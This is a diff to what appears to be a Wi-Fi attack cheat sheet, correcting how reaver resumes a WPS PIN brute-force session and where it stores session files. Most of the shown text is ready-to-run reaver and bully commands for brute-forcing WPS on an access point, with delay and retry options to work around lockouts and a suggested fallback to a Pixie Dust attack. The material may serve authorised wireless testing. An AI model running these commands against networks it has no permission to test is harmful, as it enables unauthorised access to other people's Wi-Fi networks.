@@ -71,14 +71,16 @@ sudo reaver -i wlan0mon -b <BSSID> -c <CH> -vvv
 #   -N         don't send NACK packets (some APs)
 #   --dh-small / -S  small DH keys (faster on some APs)
 sudo reaver -i wlan0mon -b <BSSID> -c <CH> -d 15 -l 300 -r 3:60 -vvv
-sudo reaver -i wlan0mon -b <BSSID> -c <CH> --restore    # resume saved session after a lockout
+sudo reaver -i wlan0mon -b <BSSID> -c <CH> -vvv          # re-run: reaver asks "Restore previous session for <BSSID>? [n/Y]"
+sudo reaver -i wlan0mon -b <BSSID> -c <CH> -s <file>.wpc  # -s/--session=<file>: restore a specific session file
 sudo bully -b <BSSID> -c <CH> -B wlan0mon               # bully online brute alternative
 ```
 
 ## 7. Lockout handling
 
 ```bash
-# reaver stores session state in /var/lib/reaver (or ~/.reaver) -> --restore resumes where it stopped.
+# reaver (t6x fork) saves <BSSID>.wpc under its config dir (typically /etc/reaver on Kali packages,
+# /usr/local/etc/reaver for source builds) and offers to restore it on the next run; there is no --restore flag.
 # Some APs auto-unlock after minutes/hours; others stay locked until reboot. Respect it — don't hammer.
 # Pixie Dust is immune to most lockout (single transaction) — fall back to it if brute locks out.
 ```
